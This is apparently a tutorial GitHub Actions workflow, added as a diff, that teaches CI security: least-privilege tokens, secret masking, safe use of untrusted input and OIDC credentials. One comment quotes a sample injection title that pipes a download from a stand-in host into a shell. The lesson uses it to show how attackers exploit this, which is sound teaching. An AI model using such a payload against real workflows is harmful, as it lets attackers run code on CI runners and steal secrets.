@@ -1,0 +1,111 @@
+# =================================================================================================
+# Lesson 07 · Security
+# Guide: lessons/07-security.md
+#
+# A workflow runs code with access to your repository and its secrets. This lesson shows the habits
+# that keep that access small: least-privilege tokens, pinned actions, masked secrets, safe use of
+# untrusted input, and short-lived cloud credentials through OpenID Connect (OIDC).
+# =================================================================================================
+
+name: "07 · Security"
+
+on:
+  push:
+    branches: [main]
+  pull_request:
+  workflow_dispatch:
+
+# Least privilege, step 1: the workflow-wide default is NO permission at all...
+permissions: {}
+
+jobs:
+  token-permissions:
+    name: The GITHUB_TOKEN and its permissions
+    runs-on: ubuntu-latest
+    timeout-minutes: 5
+    # ...and each job asks only for what it needs. This job reads repository contents.
+    permissions:
+      contents: read
+    steps:
+      # GitHub creates a fresh GITHUB_TOKEN for every job and revokes it when the job ends. Its
+      # permissions are exactly the ones granted above.
+      - name: Use the token with the GitHub CLI (preinstalled on hosted runners)
+        env:
+          GH_TOKEN: ${{ github.token }}
+        run: |
+          gh api "repos/${{ github.repository }}/commits?per_page=3" --jq '.[].commit.message' | head -3
+
+      # The same token cannot do what it was not granted: creating an issue needs issues: write.
+      - name: Prove that the token cannot write issues
+        env:
+          GH_TOKEN: ${{ github.token }}
+        run: |
+          if gh issue create --repo "${{ github.repository }}" --title "should fail" --body "x" 2>/dev/null; then
+            echo "::error::the token was allowed to create an issue"
+            exit 1
+          fi
+          echo "As expected, the token is not allowed to create issues."
+
+  secrets-and-masking:
+    name: Secrets and masking
+    runs-on: ubuntu-latest
+    timeout-minutes: 5
+    permissions: {}
+    steps:
+      # Secrets are read from the "secrets" context and should be passed to commands through
+      # environment variables. A secret that is not defined is an empty string, not an error.
+      - name: Read an (unset) repository secret safely
+        env:
+          API_KEY: ${{ secrets.EXAMPLE_API_KEY }}
+        run: |
+          if [ -z "$API_KEY" ]; then
+            echo "EXAMPLE_API_KEY is not set (add one under Settings > Secrets and variables > Actions)."
+          else
+            echo "EXAMPLE_API_KEY is set; its value is masked as *** in every log line."
+          fi
+
+      # Values that are secret but not stored as secrets (a token you fetched, a generated
+      # password) can be masked with the add-mask workflow command.
+      - name: Mask a value generated at run time
+        run: |
+          password=$(openssl rand -hex 12)
+          echo "::add-mask::$password"
+          echo "The generated password is: $password   <- the log shows *** instead"
+
+  untrusted-input:
+    name: Handle untrusted input safely
+    runs-on: ubuntu-latest
+    timeout-minutes: 5
+    permissions: {}
+    steps:
+      # Script injection: text such as a pull-request title is written by whoever opened it. If it
+      # were pasted directly into a script with ${{ github.event.pull_request.title }}, a title like
+      #   "; curl evil.example | sh #
+      # would run as a command. Passing it through an environment variable makes the shell treat it
+      # as data, never as code.
+      - name: Print the event's title or commit message safely
+        env:
+          TITLE: ${{ github.event.pull_request.title || github.event.head_commit.message || 'manual run' }}
+        run: |
+          printf 'Received: %s\n' "$TITLE"
+
+  oidc:
+    name: Short-lived credentials with OIDC
+    runs-on: ubuntu-latest
+    timeout-minutes: 5
+    # id-token: write lets the job ask GitHub for an OIDC token: a signed, short-lived JSON Web Token
+    # that says which repository, branch and workflow is running. Cloud providers (AWS, Azure, GCP)
+    # can trust it and hand out temporary credentials, so no long-lived cloud keys are stored in
+    # GitHub at all.
+    permissions:
+      id-token: write
+    steps:
+      - name: Request an OIDC token and show its claims (not the token itself)
+        run: |
+          token=$(curl -fsS -H "Authorization: bearer $ACTIONS_ID_TOKEN_REQUEST_TOKEN" \
+            "$ACTIONS_ID_TOKEN_REQUEST_URL&audience=lesson-07" | jq -r .value)
+          echo "::add-mask::$token"
+          # A JWT is three base64url parts: header.payload.signature. Decode the payload.
+          payload=$(cut -d. -f2 <<<"$token" | tr '_-' '/+')
+          while [ $(( ${#payload} % 4 )) -ne 0 ]; do payload="${payload}="; done
+          base64 -d <<<"$payload" | jq '{iss, aud, sub, repository, ref, workflow, event_name, exp, iat}'
